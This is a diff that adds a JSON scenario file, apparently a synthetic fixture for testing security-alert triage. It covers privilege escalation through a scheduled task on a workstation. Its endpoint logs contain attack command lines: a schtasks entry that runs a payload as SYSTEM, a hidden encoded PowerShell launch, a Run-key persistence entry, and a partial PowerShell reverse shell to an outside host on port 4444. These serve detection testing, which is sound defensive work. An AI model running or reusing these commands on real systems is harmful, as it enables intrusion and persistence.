@@ -1,0 +1,54 @@
+{
+  "meta": {
+    "id": "04_privilege_escalation",
+    "name": "Privilege Escalation via Scheduled Task",
+    "description": "A low-privilege account creates a scheduled task that runs a payload as SYSTEM, followed by persistence mechanisms being established.",
+    "mitre_techniques": ["T1053.005", "T1548.002", "T1547.001", "T1059.001"],
+    "severity": "high"
+  },
+  "alert": {
+    "id": "alert-004",
+    "type": "Scheduled Task Created by Non-Admin User",
+    "severity": "high",
+    "source_ip": "10.10.6.33",
+    "target_user": "t.brooks",
+    "target_host": "CORP-WS-033",
+    "timestamp": "2025-03-22T11:08:17Z",
+    "scenario_id": "04_privilege_escalation"
+  },
+  "auth_logs": [
+    {"timestamp": "2025-03-22T08:55:01Z", "source_ip": "10.10.6.33", "username": "t.brooks", "target_host": "CORP-WS-033", "event_type": "success", "failure_reason": null, "logon_type": "Interactive"},
+    {"timestamp": "2025-03-22T10:45:12Z", "source_ip": "192.168.100.5", "username": "t.brooks", "target_host": "CORP-WS-033", "event_type": "success", "failure_reason": null, "logon_type": "Network"},
+    {"timestamp": "2025-03-22T11:05:00Z", "source_ip": "10.10.6.33", "username": "SYSTEM", "target_host": "CORP-WS-033", "event_type": "success", "failure_reason": null, "logon_type": "Service"}
+  ],
+  "network_logs": [
+    {"timestamp": "2025-03-22T10:44:50Z", "source_ip": "192.168.100.5", "dest_ip": "10.10.6.33", "dest_port": 8080, "protocol": "TCP", "bytes_sent": 244800, "bytes_received": 8192, "connection_count": 1, "duration_seconds": 38},
+    {"timestamp": "2025-03-22T11:08:30Z", "source_ip": "10.10.6.33", "dest_ip": "192.168.100.5", "dest_port": 4444, "protocol": "TCP", "bytes_sent": 12800, "bytes_received": 98400, "connection_count": 1, "duration_seconds": 3600},
+    {"timestamp": "2025-03-22T11:08:30Z", "source_ip": "10.10.6.33", "dest_ip": "8.8.8.8", "dest_port": 53, "protocol": "UDP", "bytes_sent": 512, "bytes_received": 512, "connection_count": 120, "duration_seconds": 3600}
+  ],
+  "endpoint_logs": [
+    {"timestamp": "2025-03-22T10:45:20Z", "hostname": "CORP-WS-033", "username": "t.brooks", "event_type": "file_write", "process_name": "chrome.exe", "file_path": "C:\\Users\\t.brooks\\Downloads\\invoice_march.exe", "pid": 7710, "parent_pid": 7700},
+    {"timestamp": "2025-03-22T10:46:05Z", "hostname": "CORP-WS-033", "username": "t.brooks", "event_type": "process_creation", "process_name": "invoice_march.exe", "parent_process": "explorer.exe", "command_line": "invoice_march.exe", "pid": 7745, "parent_pid": 1024},
+    {"timestamp": "2025-03-22T10:46:08Z", "hostname": "CORP-WS-033", "username": "t.brooks", "event_type": "process_creation", "process_name": "cmd.exe", "parent_process": "invoice_march.exe", "command_line": "cmd.exe /c schtasks /create /tn \"Windows Update Helper\" /tr \"C:\\Windows\\Temp\\winupd.exe\" /sc onlogon /ru SYSTEM /f", "pid": 7750, "parent_pid": 7745},
+    {"timestamp": "2025-03-22T10:46:10Z", "hostname": "CORP-WS-033", "username": "t.brooks", "event_type": "file_write", "process_name": "invoice_march.exe", "file_path": "C:\\Windows\\Temp\\winupd.exe", "pid": 7745, "parent_pid": 1024},
+    {"timestamp": "2025-03-22T11:05:02Z", "hostname": "CORP-WS-033", "username": "SYSTEM", "event_type": "process_creation", "process_name": "winupd.exe", "parent_process": "svchost.exe", "command_line": "winupd.exe", "pid": 1204, "parent_pid": 812},
+    {"timestamp": "2025-03-22T11:05:10Z", "hostname": "CORP-WS-033", "username": "SYSTEM", "event_type": "process_creation", "process_name": "powershell.exe", "parent_process": "winupd.exe", "command_line": "powershell -nop -w hidden -ep bypass -enc JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0AA==", "pid": 1210, "parent_pid": 1204},
+    {"timestamp": "2025-03-22T11:05:15Z", "hostname": "CORP-WS-033", "username": "SYSTEM", "event_type": "registry_change", "process_name": "powershell.exe", "file_path": "HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\\WindowsDefenderUpdater", "pid": 1210, "parent_pid": 1204},
+    {"timestamp": "2025-03-22T11:08:17Z", "hostname": "CORP-WS-033", "username": "SYSTEM", "event_type": "process_creation", "process_name": "powershell.exe", "parent_process": "winupd.exe", "command_line": "powershell -nop -w hidden -c $c=New-Object Net.Sockets.TCPClient('192.168.100.5',4444);$s=$c.GetStream();...", "pid": 1225, "parent_pid": 1204}
+  ],
+  "users": {
+    "t.brooks": {
+      "username": "t.brooks",
+      "full_name": "Tyler Brooks",
+      "department": "Marketing",
+      "role": "Marketing Coordinator",
+      "typical_hours": "09:00-17:00 Mon-Fri",
+      "normal_locations": ["10.10.6.33"],
+      "admin_privileges": false,
+      "domain_admin": false,
+      "recent_access_changes": null,
+      "mfa_enrolled": true,
+      "last_password_change": "2025-01-20T14:00:00Z"
+    }
+  }
+}
